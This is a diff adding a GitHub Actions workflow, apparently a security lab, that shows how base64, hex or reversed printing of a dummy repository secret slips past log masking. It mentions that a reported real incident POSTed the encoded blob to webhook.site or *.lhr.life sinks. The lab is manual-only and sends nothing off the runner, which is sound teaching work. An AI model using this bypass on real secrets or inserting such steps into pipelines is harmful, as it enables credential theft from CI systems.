@@ -1,0 +1,57 @@
+name: "Lab A — secret masking bypass (educational)"
+
+# pipebreach — hashicorp-ci-breach-lab
+#
+# SAFE / SYNTHETIC demonstration of the technique reported in the HashiCorp
+# December 2026 CI incident: encoding a secret before printing it bypasses the
+# log masking that GitHub Actions applies to raw secret values.
+#
+#   - Runs ONLY on manual dispatch — never on push or pull_request.
+#   - Uses a DUMMY repository secret (FAKE_RELEASE_KEY). Set it first:
+#       gh secret set FAKE_RELEASE_KEY --body 'pb_demo_not-a-real-secret_0xDEADBEEF'
+#   - The "exfil" stays in this job's own log. It contacts no external host.
+#
+# The point is the masking bypass, not the exfiltration.
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  masking:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Baseline — GitHub masks the raw secret
+        env:
+          SECRET: ${{ secrets.FAKE_RELEASE_KEY }}
+        run: |
+          if [ -z "$SECRET" ]; then
+            echo "FAKE_RELEASE_KEY is not set. Run:"
+            echo "  gh secret set FAKE_RELEASE_KEY --body 'pb_demo_not-a-real-secret_0xDEADBEEF'"
+            exit 1
+          fi
+          echo "Printing the registered secret straight to the log:"
+          echo "$SECRET"
+          echo "(^ a registered secret is replaced with *** — masking works here.)"
+
+      - name: Bypass — encode before printing
+        env:
+          SECRET: ${{ secrets.FAKE_RELEASE_KEY }}
+        run: |
+          echo "base64:"
+          printf '%s' "$SECRET" | base64
+          echo "hex:"
+          printf '%s' "$SECRET" | xxd -p
+          echo "reversed:"
+          printf '%s' "$SECRET" | rev
+          echo
+          echo "GitHub masks the exact secret string, not arbitrary transforms of it."
+          echo "Each line above round-trips back to the secret once it is off-platform."
+
+      - name: What the real incident did differently
+        run: |
+          echo "In the reported attack the encoded blob was POSTed to an external"
+          echo "sink (webhook.site / *.lhr.life). This lab keeps it in the job log."
+          echo "Detection and defense notes: labs/01-actions-secret-exfil/README.md"
